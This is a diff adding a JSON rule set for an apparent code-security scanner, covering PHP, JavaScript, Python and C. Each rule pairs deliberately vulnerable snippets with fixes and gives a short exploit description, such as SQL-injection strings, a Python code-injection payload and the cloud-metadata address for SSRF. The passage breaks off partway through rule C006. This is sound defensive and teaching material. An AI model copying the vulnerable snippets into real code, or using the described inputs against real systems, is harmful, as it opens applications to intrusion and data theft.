@@ -1,0 +1,2588 @@
+[
+ {
+  "id": "PHP001",
+  "title": "Command injection",
+  "severity": "critical",
+  "cwe": 78,
+  "langs": [
+   "php"
+  ],
+  "calls": "exec|shell_exec|system|passthru|popen|proc_open|pcntl_exec",
+  "why": "a shell command is built from a value that is not fixed, so an attacker may be able to run their own commands.",
+  "fix": "Wrap every variable part in escapeshellarg(), or call proc_open() with an array so no shell is involved.",
+  "exploit": "The attacker puts shell metacharacters (`;`, `|`, `` ` ``, `$()`) in the parameter. The shell runs the appended command with the web server's privileges — reading files, opening a reverse shell, or pivoting deeper into the network.",
+  "bad": "<?php\nsystem(\"ping \" . $_GET['host']);",
+  "good": "<?php\nsystem(\"ping \" . escapeshellarg($_GET['host']));",
+  "more": [
+   {
+    "bad": "<?php\n$file = $_POST['file'];\n$out = shell_exec(\"convert $file out.png\");",
+    "good": "<?php\n$file = $_POST['file'];\n$out = shell_exec('convert ' . escapeshellarg($file) . ' out.png');"
+   },
+   {
+    "bad": "<?php\nexec('git log ' . $branch, $lines);",
+    "good": "<?php\nproc_open(['git', 'log', $branch], [], $pipes);"
+   }
+  ]
+ },
+ {
+  "id": "PHP002",
+  "title": "SQL injection",
+  "severity": "critical",
+  "cwe": 89,
+  "langs": [
+   "php"
+  ],
+  "calls": "mysqli_query|mysql_query|mysqli_multi_query|pg_query|sqlite_query|mysqli_prepare",
+  "methods": "query|exec|prepare|multi_query|real_query",
+  "why": "variables are pasted straight into an SQL query, so input can change what the query does.",
+  "fix": "Use a prepared statement with placeholders and pass the values separately.",
+  "exploit": "The attacker closes the value with a quote and appends SQL: `' OR '1'='1` to bypass a login, `UNION SELECT ...` to dump other tables such as password hashes, or (where stacked queries or `INTO OUTFILE` are allowed) to write a web shell.",
+  "bad": "<?php\n$id = $_GET['id'];\n$sql = \"SELECT * FROM users WHERE id = $id\";\n$db->query($sql);",
+  "good": "<?php\n$stmt = $db->prepare(\"SELECT * FROM users WHERE id = ?\");\n$stmt->execute([$_GET['id']]);",
+  "more": [
+   {
+    "bad": "<?php\n$r = mysqli_query($db, \"DELETE FROM posts WHERE id = \" . $_POST['id']);",
+    "good": "<?php\n$s = $db->prepare('DELETE FROM posts WHERE id = ?');\n$s->bind_param('i', $_POST['id']);\n$s->execute();"
+   },
+   {
+    "bad": "<?php\n$pdo->query(\"SELECT * FROM shop WHERE name LIKE '%{$_GET['q']}%'\");",
+    "good": "<?php\n$s = $pdo->prepare('SELECT * FROM shop WHERE name LIKE ?');\n$s->execute(['%' . $_GET['q'] . '%']);"
+   }
+  ]
+ },
+ {
+  "id": "PHP003",
+  "title": "Cross-site scripting (XSS)",
+  "severity": "high",
+  "cwe": 79,
+  "langs": [
+   "php"
+  ],
+  "statement": {
+   "source": "(?:\\becho\\b|\\bprint\\b|<\\?=)",
+   "flags": ""
+  },
+  "why": "user input is printed into the page without escaping, so it can inject scripts.",
+  "fix": "Escape on output: htmlspecialchars($value, ENT_QUOTES, 'UTF-8').",
+  "exploit": "The attacker places a `<script>` or an event handler (e.g. `onerror=`) in the input and lures a victim to the crafted URL (reflected) or gets it stored. It runs in the victim's session: stealing cookies, making requests as them, or capturing keystrokes.",
+  "bad": "<?php\necho \"Hello \" . $_GET['name'];",
+  "good": "<?php\necho \"Hello \" . htmlspecialchars($_GET['name'], ENT_QUOTES, 'UTF-8');",
+  "more": [
+   {
+    "bad": "<?php $q = $_GET['q']; ?>\n<p>Results for <?= $q ?></p>",
+    "good": "<?php $q = $_GET['q']; ?>\n<p>Results for <?= htmlspecialchars($q) ?></p>"
+   },
+   {
+    "bad": "<?php\nprint '<a href=\"' . $_SERVER['PHP_SELF'] . '\">';",
+    "good": "<?php\nprint '<a href=\"' . htmlspecialchars($_SERVER['PHP_SELF']) . '\">';"
+   }
+  ]
+ },
+ {
+  "id": "PHP004",
+  "title": "File inclusion",
+  "severity": "critical",
+  "cwe": 98,
+  "langs": [
+   "php"
+  ],
+  "statement": {
+   "source": "(?<![\\w$>:])(?:include|require)(?:_once)?\\b",
+   "flags": ""
+  },
+  "why": "user input decides which file is executed as PHP.",
+  "fix": "Look the value up in a fixed list of allowed pages and include the mapped path.",
+  "exploit": "With `../` the attacker reads source or config files; with the `php://filter` or `data://` wrappers, or a file they uploaded earlier, they get their own PHP executed — turning file inclusion into remote code execution.",
+  "bad": "<?php\ninclude $_GET['page'] . '.php';",
+  "good": "<?php\n$pages = ['home' => 'home.php'];\ninclude 'home.php';",
+  "more": [
+   {
+    "bad": "<?php\n$lang = $_COOKIE['lang'];\nrequire_once 'lang/' . $lang;",
+    "good": "<?php\n$lang = in_array($_COOKIE['lang'], ['en', 'de'], true) ? 'en' : 'de';\nrequire_once 'lang/en.php';"
+   }
+  ]
+ },
+ {
+  "id": "PHP005",
+  "title": "Code injection",
+  "severity": "high",
+  "cwe": 95,
+  "langs": [
+   "php"
+  ],
+  "calls": "eval|create_function",
+  "why": "a runtime value is executed as PHP code.",
+  "fix": "Remove the dynamic code. Use a callable, a match expression, or json_decode() for data.",
+  "exploit": "Whatever the attacker supplies is run as PHP. They call `system()`, read secrets, or drop a persistent backdoor — full remote code execution.",
+  "bad": "<?php\neval($code);",
+  "good": "<?php\n$handler = $handlers['save'];\n$handler();",
+  "more": [
+   {
+    "bad": "<?php\n$f = create_function('$a', $body);",
+    "good": "<?php\n$f = fn($a) => $a * 2;"
+   }
+  ]
+ },
+ {
+  "id": "PHP006",
+  "title": "Unsafe deserialization",
+  "severity": "high",
+  "cwe": 502,
+  "langs": [
+   "php"
+  ],
+  "calls": "unserialize",
+  "why": "unserialize() on data someone can alter lets them create arbitrary objects, which can lead to code execution.",
+  "fix": "Use json_decode(), or pass ['allowed_classes' => false] as the second argument.",
+  "exploit": "The attacker crafts a serialized object. On `unserialize()` PHP rebuilds it and its magic methods (`__wakeup`, `__destruct`) fire a 'POP' gadget chain through the app's own classes, reaching a file write, SQL query, or code execution.",
+  "bad": "<?php\n$prefs = unserialize($_COOKIE['prefs']);",
+  "good": "<?php\n$prefs = json_decode($_COOKIE['prefs'], true);",
+  "more": [
+   {
+    "bad": "<?php\n$cart = unserialize(base64_decode($_POST['cart']));",
+    "good": "<?php\n$cart = unserialize($data, ['allowed_classes' => false]);"
+   }
+  ]
+ },
+ {
+  "id": "PHP007",
+  "title": "Path traversal or SSRF",
+  "severity": "high",
+  "cwe": 22,
+  "langs": [
+   "php"
+  ],
+  "calls": "file_get_contents|file_put_contents|fopen|readfile|file|unlink|copy|rename|rmdir|scandir|curl_init",
+  "why": "user input chooses a file path or URL, so \"../\" or an internal address can reach things it should not.",
+  "fix": "Use basename() plus a fixed directory for files, and an allow-list of hosts for URLs.",
+  "exploit": "`../` sequences climb out of the intended folder to read `/etc/passwd` or a config file holding DB credentials. For URL arguments, pointing at `http://169.254.169.254/` (cloud metadata) or internal services reaches hosts the firewall was meant to protect (SSRF).",
+  "bad": "<?php\nreadfile('uploads/' . $_GET['f']);",
+  "good": "<?php\nreadfile('uploads/' . basename($_GET['f']));",
+  "more": [
+   {
+    "bad": "<?php\n$page = file_get_contents($_GET['url']);",
+    "good": "<?php\n$page = file_get_contents('https://api.example.com/news');"
+   },
+   {
+    "bad": "<?php\n$f = $_POST['file'];\nunlink('tmp/' . $f);",
+    "good": "<?php\n$f = basename($_POST['file']);\nunlink('tmp/' . $f);"
+   }
+  ]
+ },
+ {
+  "id": "PHP008",
+  "title": "Unsafe file upload",
+  "severity": "high",
+  "cwe": 434,
+  "langs": [
+   "php"
+  ],
+  "calls": "move_uploaded_file",
+  "why": "the uploaded file keeps a name chosen by the user, so someone can upload a .php file and run it.",
+  "fix": "Generate the name yourself, check the extension against an allow-list, and store uploads outside the web root.",
+  "exploit": "The attacker uploads `shell.php` with an image MIME type. Because the file keeps its name and lands in the web root, simply requesting the uploaded URL executes their code — full remote code execution.",
+  "bad": "<?php\nmove_uploaded_file($_FILES['f']['tmp_name'], 'up/' . $_FILES['f']['name']);",
+  "good": "<?php\n$name = bin2hex(random_bytes(16)) . '.png';\nmove_uploaded_file($_FILES['f']['tmp_name'], '/srv/uploads/' . $name);",
+  "more": [
+   {
+    "bad": "<?php\n$name = $_FILES['pic']['name'];\nmove_uploaded_file($_FILES['pic']['tmp_name'], \"img/$name\");",
+    "good": "<?php\n$name = uniqid() . '.jpg';\nmove_uploaded_file($_FILES['pic']['tmp_name'], \"img/$name\");"
+   }
+  ]
+ },
+ {
+  "id": "PHP009",
+  "title": "Variables overwritten by user input",
+  "severity": "high",
+  "cwe": 621,
+  "langs": [
+   "php"
+  ],
+  "calls": "extract|parse_str",
+  "why": "request parameters become local variables and can overwrite ones such as $isAdmin.",
+  "fix": "Read the keys you expect one by one. For parse_str(), always pass the result array.",
+  "exploit": "The attacker adds a request parameter whose name matches an internal variable such as `isAdmin` or `authenticated`, overwriting it and skipping the check the code relied on.",
+  "bad": "<?php\nextract($_POST);",
+  "good": "<?php\nparse_str($query, $result);",
+  "more": [
+   {
+    "bad": "<?php\nextract($_GET, EXTR_OVERWRITE);",
+    "good": "<?php\n$page = (int) $_GET['page'];"
+   },
+   {
+    "bad": "<?php\nparse_str($_SERVER['QUERY_STRING']);",
+    "good": "<?php\nparse_str($_SERVER['QUERY_STRING'], $args);"
+   }
+  ]
+ },
+ {
+  "id": "PHP010",
+  "title": "Open redirect",
+  "severity": "medium",
+  "cwe": 601,
+  "langs": [
+   "php"
+  ],
+  "calls": "header",
+  "why": "user input decides where the browser is sent, which helps phishing.",
+  "fix": "Redirect only to local paths or hosts from an allow-list.",
+  "exploit": "The attacker shares a link to the trusted domain that silently bounces to their phishing or token-stealing page. Victims and filters trust the original host, which makes credential theft and OAuth redirect abuse far more effective.",
+  "bad": "<?php\nheader('Location: ' . $_GET['next']);",
+  "good": "<?php\nheader('Location: /dashboard');",
+  "more": [
+   {
+    "bad": "<?php\n$to = $_REQUEST['return'];\nheader(\"Location: $to\");",
+    "good": "<?php\n$pages = ['home' => '/', 'shop' => '/shop'];\nheader('Location: ' . $pages['home']);"
+   }
+  ]
+ },
+ {
+  "id": "PHP011",
+  "title": "Loose comparison of a secret",
+  "severity": "medium",
+  "cwe": 697,
+  "langs": [
+   "php"
+  ],
+  "pattern": {
+   "source": "\\$\\w{0,40}(?:hash|token|passw|signature|hmac|digest)\\w{0,40}\\s*[!=]=(?!=)\\s*(?!\\s*(?:null|true|false|\\d|''|\"\"))[^\\s;)]+",
+   "flags": "i"
+  },
+  "why": "== converts types (\"0e1\" == \"0e2\" is true) and leaks timing.",
+  "fix": "Use hash_equals($known, $given), or password_verify() for passwords.",
+  "exploit": "With `==`, PHP's type juggling makes 'magic hash' strings (`0e123...` compared to another `0e...` hash) or values like `true`/arrays equal a secret, bypassing a token or password check. The comparison also leaks timing.",
+  "bad": "<?php\nif ($token == $given) { login(); }",
+  "good": "<?php\nif (hash_equals($token, $given)) { login(); }",
+  "more": [
+   {
+    "bad": "<?php\nif ($user_hash != $row) { die(); }",
+    "good": "<?php\nif (!hash_equals($user_hash, $row)) { die(); }"
+   }
+  ]
+ },
+ {
+  "id": "PHP012",
+  "title": "Debug information exposed",
+  "severity": "low",
+  "cwe": 200,
+  "langs": [
+   "php"
+  ],
+  "calls": "phpinfo|ini_set",
+  "why": "visitors can see server settings or error details.",
+  "fix": "Remove it before deploying; log errors instead of displaying them.",
+  "exploit": "The attacker reads the exposed `phpinfo()` or error output to learn absolute paths, PHP version and extensions, and sometimes secrets, then tailors a precise follow-up attack.",
+  "bad": "<?php\nini_set('display_errors', '1');",
+  "good": "<?php\nini_set('display_errors', '0');",
+  "more": [
+   {
+    "bad": "<?php\nphpinfo();",
+    "good": "<?php\nerror_log(PHP_VERSION);"
+   }
+  ]
+ },
+ {
+  "id": "JS001",
+  "title": "Code injection",
+  "severity": "high",
+  "cwe": 95,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "eval|new\\s+Function|Function",
+  "why": "a runtime value is executed as code.",
+  "fix": "Use JSON.parse() for data, or a lookup table of functions for behaviour.",
+  "exploit": "The attacker-supplied text runs as JavaScript inside the Node process: spawning OS commands, reading files, or exfiltrating environment variables and secrets.",
+  "bad": "eval(userCode);",
+  "good": "const data = JSON.parse(userCode);",
+  "more": [
+   {
+    "bad": "const run = new Function('x', body);",
+    "good": "const run = operations[name];"
+   },
+   {
+    "bad": "window.result = eval('(' + text + ')');",
+    "good": "window.result = JSON.parse(text);"
+   }
+  ]
+ },
+ {
+  "id": "JS002",
+  "title": "Cross-site scripting (DOM)",
+  "severity": "medium",
+  "cwe": 79,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "document\\.write(?:ln)?",
+  "methods": "insertAdjacentHTML",
+  "statement": {
+   "source": "\\.(?:innerHTML|outerHTML)\\s*\\+?=(?!=)|\\bdangerouslySetInnerHTML\\s*=(?!=)",
+   "flags": ""
+  },
+  "why": "a runtime value is inserted as HTML, so any script inside it runs.",
+  "fix": "Use textContent, or clean the HTML with DOMPurify.sanitize() first.",
+  "exploit": "The attacker crafts a URL whose fragment or query is written into `innerHTML`; the victim opens it and the injected handler runs in their session (cookie theft, actions as them). Fragment payloads (`#...`) never reach the server, so they slip past server-side filters and WAFs.",
+  "bad": "box.innerHTML = \"<b>\" + name + \"</b>\";",
+  "good": "box.textContent = name;",
+  "more": [
+   {
+    "bad": "list.insertAdjacentHTML('beforeend', '<li>' + item + '</li>');",
+    "good": "const li = document.createElement('li');\nli.textContent = item;\nlist.append(li);"
+   },
+   {
+    "bad": "document.write('<p>' + location.hash + '</p>');",
+    "good": "p.textContent = location.hash;"
+   },
+   {
+    "bad": "page.innerHTML = marked(text);",
+    "good": "page.innerHTML = DOMPurify.sanitize(marked(text));"
+   }
+  ]
+ },
+ {
+  "id": "JS003",
+  "title": "Command injection",
+  "severity": "critical",
+  "cwe": 78,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "(?:child_process|cp)\\.exec(?:Sync)?|exec(?:Sync)?",
+  "why": "a shell command is built from a value that is not fixed.",
+  "fix": "Use execFile() or spawn() with an argument array, without shell: true.",
+  "exploit": "Shell metacharacters in the input reach the spawned shell, so the attacker runs arbitrary commands with the privileges of the Node process.",
+  "bad": "const { exec } = require('child_process');\nexec('ls ' + dir);",
+  "good": "const { execFile } = require('child_process');\nexecFile('ls', [dir]);",
+  "more": [
+   {
+    "bad": "const cp = require('child_process');\ncp.execSync(`git checkout ${branch}`);",
+    "good": "const cp = require('child_process');\ncp.execFileSync('git', ['checkout', branch]);"
+   }
+  ]
+ },
+ {
+  "id": "JS004",
+  "title": "SQL injection",
+  "severity": "critical",
+  "cwe": 89,
+  "langs": [
+   "javascript"
+  ],
+  "methods": "query|execute|raw|exec|\\$queryRawUnsafe|\\$executeRawUnsafe",
+  "why": "variables are pasted straight into an SQL query.",
+  "fix": "Use placeholders: db.query('... WHERE id = ?', [id]).",
+  "exploit": "The attacker injects SQL through the unescaped value — quote breakout for auth bypass, `UNION SELECT` to read other tables. An ORM's raw/unsafe query methods do not escape for you.",
+  "bad": "db.query(`SELECT * FROM users WHERE id = ${req.params.id}`);",
+  "good": "db.query('SELECT * FROM users WHERE id = ?', [req.params.id]);",
+  "more": [
+   {
+    "bad": "const q = 'DELETE FROM posts WHERE id = ' + req.body.id;\ndb.execute(q);",
+    "good": "db.execute('DELETE FROM posts WHERE id = ?', [req.body.id]);"
+   },
+   {
+    "bad": "await prisma.$queryRawUnsafe(`SELECT * FROM users WHERE name = '${name}'`);",
+    "good": "await prisma.$queryRaw`SELECT * FROM users WHERE name = ${name}`;"
+   }
+  ]
+ },
+ {
+  "id": "JS005",
+  "title": "Path traversal",
+  "severity": "high",
+  "cwe": 22,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "(?:fs|fsp|fs\\.promises)\\.(?:readFile|writeFile|appendFile|unlink|rm|readdir|createReadStream|createWriteStream)(?:Sync)?",
+  "methods": "sendFile|download",
+  "why": "user input chooses a file path, so \"../\" can reach files outside the intended folder.",
+  "fix": "Use path.basename(), or resolve the path and check it still starts with your base directory.",
+  "exploit": "`../` sequences let the attacker read `.env`, source code, or SSH keys outside the intended directory; the write variants can plant or clobber files.",
+  "bad": "fs.readFile('files/' + req.query.name, cb);",
+  "good": "fs.readFile('files/' + path.basename(req.query.name), cb);",
+  "more": [
+   {
+    "bad": "res.sendFile('/srv/files/' + req.params.name);",
+    "good": "res.sendFile(path.basename(req.params.name), { root: '/srv/files' });"
+   },
+   {
+    "bad": "const f = req.query.f;\nfs.unlinkSync('up/' + f);",
+    "good": "const f = path.basename(req.query.f);\nfs.unlinkSync('up/' + f);"
+   }
+  ]
+ },
+ {
+  "id": "JS006",
+  "title": "SSRF or open redirect",
+  "severity": "medium",
+  "cwe": 918,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "fetch|axios(?:\\.\\w+)?|got|res\\.redirect|https?\\.get",
+  "why": "user input decides which address is contacted or redirected to.",
+  "fix": "Check the host against an allow-list, or accept only relative paths.",
+  "exploit": "The attacker forces the server to request an internal URL — cloud metadata for temporary credentials, admin-only endpoints, or port scans of the internal network — or, for redirects, bounces users to a phishing site.",
+  "bad": "res.redirect(req.query.next);",
+  "good": "res.redirect('/home');",
+  "more": [
+   {
+    "bad": "const r = await fetch(req.body.url);",
+    "good": "const r = await fetch('https://api.example.com/items/' + encodeURIComponent(req.body.id));"
+   },
+   {
+    "bad": "axios.get(`http://${req.query.host}/status`);",
+    "good": "axios.get('http://status.internal/status');"
+   }
+  ]
+ },
+ {
+  "id": "JS007",
+  "title": "Cross-site scripting (response)",
+  "severity": "high",
+  "cwe": 79,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "res\\.(?:send|write|end)",
+  "why": "user input is returned as HTML without escaping.",
+  "fix": "Escape it, render it through a template engine that escapes by default, or use res.json().",
+  "exploit": "The reflected value is returned inside the HTML response, so an attacker's `<script>` runs in the victim's browser within the site's origin.",
+  "bad": "res.send('<h1>' + req.query.name + '</h1>');",
+  "good": "res.json({ name: req.query.name });",
+  "more": [
+   {
+    "bad": "const { q } = req.query;\nres.send(`Nothing found for ${q}`);",
+    "good": "const { q } = req.query;\nres.send(`Nothing found for ${escapeHtml(q)}`);"
+   }
+  ]
+ },
+ {
+  "id": "PY001",
+  "title": "Code injection",
+  "severity": "high",
+  "cwe": 95,
+  "langs": [
+   "python"
+  ],
+  "calls": "eval|exec",
+  "why": "a runtime value is executed as Python code.",
+  "fix": "Use ast.literal_eval() or json.loads() for data.",
+  "exploit": "Input such as `__import__('os').system('id')` is executed as Python, giving the attacker arbitrary code execution in the process.",
+  "bad": "eval(expr)",
+  "good": "import ast\nast.literal_eval(expr)",
+  "more": [
+   {
+    "bad": "exec(open(path).read())",
+    "good": "import runpy\nrunpy.run_path('plugin.py')"
+   },
+   {
+    "bad": "x = eval(request.args['sum'])",
+    "good": "x = int(request.args['a']) + int(request.args['b'])"
+   }
+  ]
+ },
+ {
+  "id": "PY002",
+  "title": "Command injection",
+  "severity": "critical",
+  "cwe": 78,
+  "langs": [
+   "python"
+  ],
+  "calls": "os\\.(?:system|popen)|subprocess\\.(?:run|call|Popen|check_output|check_call|getoutput)",
+  "why": "a value that is not fixed is passed to a shell.",
+  "fix": "Pass a list without shell=True: subprocess.run(['ls', path]).",
+  "exploit": "With `shell=True`, metacharacters in the attacker's data are interpreted by the shell, so they run commands as the application.",
+  "bad": "subprocess.run('ls ' + path, shell=True)",
+  "good": "subprocess.run(['ls', path])",
+  "more": [
+   {
+    "bad": "os.system('ping -c 1 ' + host)",
+    "good": "subprocess.run(['ping', '-c', '1', host])"
+   },
+   {
+    "bad": "subprocess.check_output(f'grep {word} log.txt', shell=True)",
+    "good": "subprocess.check_output(['grep', '--', word, 'log.txt'])"
+   }
+  ]
+ },
+ {
+  "id": "PY003",
+  "title": "Unsafe deserialization",
+  "severity": "high",
+  "cwe": 502,
+  "langs": [
+   "python"
+  ],
+  "calls": "c?[pP]ickle\\.loads?|marshal\\.loads?|yaml\\.load",
+  "why": "loading data from an untrusted source this way can execute code.",
+  "fix": "Use json.loads() or yaml.safe_load().",
+  "exploit": "A crafted payload carries code in pickle's `__reduce__` or in YAML's Python object tags; the moment the server loads it, that code runs — remote code execution.",
+  "bad": "cfg = yaml.load(data)",
+  "good": "cfg = yaml.safe_load(data)",
+  "more": [
+   {
+    "bad": "import pickle\nobj = pickle.loads(data)",
+    "good": "import json\nobj = json.loads(data)"
+   }
+  ]
+ },
+ {
+  "id": "PY004",
+  "title": "SQL injection",
+  "severity": "critical",
+  "cwe": 89,
+  "langs": [
+   "python"
+  ],
+  "methods": "execute|executemany|executescript|raw",
+  "why": "variables are pasted straight into an SQL query.",
+  "fix": "Pass values as the second argument: cur.execute(\"... WHERE id = %s\", (id,)).",
+  "exploit": "Building the query with an f-string or `%` formatting lets the attacker inject SQL: auth bypass, data extraction, or (depending on the driver) stacked statements.",
+  "bad": "cur.execute(f\"SELECT * FROM users WHERE id = {uid}\")",
+  "good": "cur.execute(\"SELECT * FROM users WHERE id = %s\", (uid,))",
+  "more": [
+   {
+    "bad": "cur.execute('DELETE FROM posts WHERE id = %s' % post_id)",
+    "good": "cur.execute('DELETE FROM posts WHERE id = %s', (post_id,))"
+   },
+   {
+    "bad": "q = 'SELECT * FROM shop WHERE name = ' + name\ncur.execute(q)",
+    "good": "q = 'SELECT * FROM shop WHERE name = ?'\ncur.execute(q, (name,))"
+   }
+  ]
+ },
+ {
+  "id": "PY005",
+  "title": "Path traversal",
+  "severity": "high",
+  "cwe": 22,
+  "langs": [
+   "python"
+  ],
+  "calls": "open|send_file|os\\.(?:remove|unlink|listdir)|shutil\\.\\w+",
+  "why": "user input chooses a file path, so \"../\" can reach files outside the intended folder.",
+  "fix": "Use secure_filename() or send_from_directory().",
+  "exploit": "`../` sequences read or write files outside the intended directory — configuration, source, or credentials.",
+  "bad": "open('files/' + request.args['name'])",
+  "good": "open('files/' + secure_filename(request.args['name']))",
+  "more": [
+   {
+    "bad": "name = request.args.get('f')\nsend_file('files/' + name)",
+    "good": "send_from_directory('files', request.args.get('f'))"
+   },
+   {
+    "bad": "os.remove('up/' + request.form['name'])",
+    "good": "os.remove('up/' + secure_filename(request.form['name']))"
+   }
+  ]
+ },
+ {
+  "id": "PY006",
+  "title": "Debug mode enabled",
+  "severity": "medium",
+  "cwe": 489,
+  "langs": [
+   "python"
+  ],
+  "pattern": {
+   "source": "\\bdebug\\s*=\\s*True\\b|^DEBUG\\s*=\\s*True\\b",
+   "flags": "im"
+  },
+  "why": "debug pages reveal source code, and the Flask/Werkzeug debugger can run commands.",
+  "fix": "Turn it off, or read the setting from the environment.",
+  "exploit": "On any unhandled error, the Werkzeug debugger shows an interactive console that runs arbitrary Python on the server. The protecting PIN is derivable from predictable machine values (and is sometimes disabled), so this commonly yields remote code execution; it also leaks source and local variables.",
+  "bad": "app.run(debug=True)",
+  "good": "app.run(debug=False)",
+  "more": [
+   {
+    "bad": "DEBUG = True",
+    "good": "DEBUG = False"
+   }
+  ]
+ },
+ {
+  "id": "PY007",
+  "title": "Server-side request forgery",
+  "severity": "high",
+  "cwe": 918,
+  "langs": [
+   "python"
+  ],
+  "calls": "(?:requests|httpx)\\.(?:get|post|put|delete|head|request)|(?:urllib\\.request\\.)?urlopen",
+  "why": "user input decides which address the server contacts, including internal ones.",
+  "fix": "Check the host against an allow-list before the request.",
+  "exploit": "The server fetches a URL the attacker chooses: cloud metadata endpoints for credentials, internal-only services, or port scans the attacker could not reach directly.",
+  "bad": "requests.get(request.args['url'])",
+  "good": "requests.get('https://api.example.com/status')",
+  "more": [
+   {
+    "bad": "url = request.json['webhook']\nrequests.post(url, json=data)",
+    "good": "requests.post(settings.WEBHOOK, json=data)"
+   }
+  ]
+ },
+ {
+  "id": "PY008",
+  "title": "Template injection",
+  "severity": "high",
+  "cwe": 1336,
+  "langs": [
+   "python"
+  ],
+  "calls": "render_template_string",
+  "why": "a runtime value becomes part of the template source and can execute code.",
+  "fix": "Keep the template fixed and pass values as variables.",
+  "exploit": "Injected Jinja2 expressions become part of the template source and traverse Python's object graph (`__class__`, `__globals__`, `os.popen`) to reach command execution — server-side template injection to RCE.",
+  "bad": "render_template_string('Hi ' + name)",
+  "good": "render_template_string('Hi {{ name }}', name=name)",
+  "more": [
+   {
+    "bad": "page = '<h1>' + request.args['t'] + '</h1>'\nrender_template_string(page)",
+    "good": "render_template('page.html', t=request.args['t'])"
+   }
+  ]
+ },
+ {
+  "id": "C001",
+  "title": "gets() cannot be used safely",
+  "severity": "critical",
+  "cwe": 242,
+  "langs": [
+   "c"
+  ],
+  "calls": "(?:std::)?gets",
+  "why": "it has no length limit, so long input always overflows the buffer.",
+  "fix": "Use fgets(buf, sizeof(buf), stdin).",
+  "exploit": "The input exceeds the fixed buffer and overruns the stack, overwriting the saved return address. The attacker redirects execution to injected shellcode or a ROP chain — the classic stack-smashing path to code execution.",
+  "bad": "void f(void) {\n  char buf[32];\n  gets(buf);\n}",
+  "good": "void f(void) {\n  char buf[32];\n  fgets(buf, sizeof(buf), stdin);\n}",
+  "more": [
+   {
+    "bad": "int main() {\n  char line[80];\n  while (gets(line)) puts(line);\n}",
+    "good": "int main() {\n  std::string line;\n  while (std::getline(std::cin, line)) std::cout << line;\n}"
+   }
+  ]
+ },
+ {
+  "id": "C002",
+  "title": "Unbounded string copy",
+  "severity": "high",
+  "cwe": 120,
+  "langs": [
+   "c"
+  ],
+  "calls": "(?:std::)?(?:strcpy|strcat|sprintf|vsprintf|stpcpy)",
+  "why": "nothing limits how much is written, so a long value overflows the destination.",
+  "fix": "Use snprintf(dst, sizeof(dst), ...) or strlcpy(), and check for truncation.",
+  "exploit": "A long source overruns the destination and overwrites whatever sits next to it — adjacent stack variables and the return address, or heap metadata — leading to a crash or, with care, to code execution.",
+  "bad": "void f(const char *s) {\n  char buf[16];\n  strcpy(buf, s);\n}",
+  "good": "void f(const char *s) {\n  char buf[16];\n  snprintf(buf, sizeof(buf), \"%s\", s);\n}",
+  "more": [
+   {
+    "bad": "void f(const char *dir, const char *name) {\n  char path[64];\n  sprintf(path, \"%s/%s\", dir, name);\n}",
+    "good": "void f(const char *dir, const char *name) {\n  char path[64];\n  int n = snprintf(path, sizeof(path), \"%s/%s\", dir, name);\n  if (n < 0 || n >= (int)sizeof(path)) return;\n}"
+   },
+   {
+    "bad": "void f(char *out, const std::string &s) {\n  std::strcpy(out, s.c_str());\n}",
+    "good": "std::string f(const std::string &s) {\n  return s;\n}"
+   },
+   {
+    "bad": "void f(char *out, const char *s) { strcat(out, s); }",
+    "good": "void f(char *out, size_t n, const char *s) { strlcat(out, s, n); }"
+   }
+  ]
+ },
+ {
+  "id": "C003",
+  "title": "Format string is not a constant",
+  "severity": "high",
+  "cwe": 134,
+  "langs": [
+   "c"
+  ],
+  "calls": "(?:std::)?(?:printf|fprintf|sprintf|snprintf|syslog)",
+  "why": "if the text contains % sequences, printf reads or writes memory it should not.",
+  "fix": "Pass a fixed format: printf(\"%s\", text).",
+  "exploit": "An attacker-controlled format string uses `%x`/`%s` to leak stack and memory contents (defeating ASLR) and `%n` to write an attacker-chosen value to an attacker-chosen address, which hijacks control flow.",
+  "bad": "void f(char *msg) { printf(msg); }",
+  "good": "void f(char *msg) { printf(\"%s\", msg); }",
+  "more": [
+   {
+    "bad": "void f(const std::string &s) { fprintf(stderr, s.c_str()); }",
+    "good": "void f(const std::string &s) { std::cerr << s; }"
+   },
+   {
+    "bad": "void f(char *m) { syslog(LOG_INFO, m); }",
+    "good": "void f(char *m) { syslog(LOG_INFO, \"%s\", m); }"
+   }
+  ]
+ },
+ {
+  "id": "C004",
+  "title": "scanf %s without a width",
+  "severity": "high",
+  "cwe": 120,
+  "langs": [
+   "c"
+  ],
+  "calls": "(?:std::)?(?:scanf|fscanf|sscanf)",
+  "why": "the input length is not limited, so it can overflow the buffer.",
+  "fix": "Give the maximum length, e.g. \"%31s\" for char buf[32].",
+  "exploit": "`%s` with no width reads unbounded input into a fixed buffer, overflowing it exactly like `strcpy` and overwriting adjacent memory or the return address.",
+  "bad": "void f(void) { char b[32]; scanf(\"%s\", b); }",
+  "good": "void f(void) { char b[32]; scanf(\"%31s\", b); }",
+  "more": [
+   {
+    "bad": "void f(FILE *h) { char w[20]; fscanf(h, \"%s\", w); }",
+    "good": "void f(FILE *h) { char w[20]; fscanf(h, \"%19s\", w); }"
+   }
+  ]
+ },
+ {
+  "id": "C005",
+  "title": "Command injection",
+  "severity": "critical",
+  "cwe": 78,
+  "langs": [
+   "c"
+  ],
+  "calls": "(?:std::)?(?:system|popen)",
+  "why": "a value that is not fixed is passed to a shell.",
+  "fix": "Use execve() or posix_spawn() with an argument array.",
+  "exploit": "Attacker data embedded in the command string reaches the shell `system()`/`popen()` spawns, so shell metacharacters run extra commands as the program.",
+  "bad": "void f(char *cmd) { system(cmd); }",
+  "good": "void f(void) { system(\"clear\"); }",
+  "more": [
+   {
+    "bad": "void f(const std::string &file) {\n  std::system((\"open \" + file).c_str());\n}",
+    "good": "void f(const char *file) {\n  execlp(\"open\", \"open\", file, (char *)NULL);\n}"
+   }
+  ]
+ },
+ {
+  "id": "C006",
+  "title": "Integer overflow in allocation size",
+  "severity": "medium",
+  "cwe": 190,
+  "langs": [
+   "c"
+  ],
+  "calls": "(?:std::)?(?:malloc|alloca)",
+  "why": "if the multiplication wraps around, the buffer is smaller than the code expects.",
+  "fix": "Use calloc(n, size), which checks this, or check n against SIZE_MAX / size first.",
+  "exploit": "A large count makes `count * size` wrap around to a small number, so the allocation is far smaller than the code assumes. The following writes run off the end of the buffer — a heap overflow that can corrupt metadata and lead to code execution.",
+  "bad": "int *f(size_t n) { return malloc(n * sizeof(int)); }",
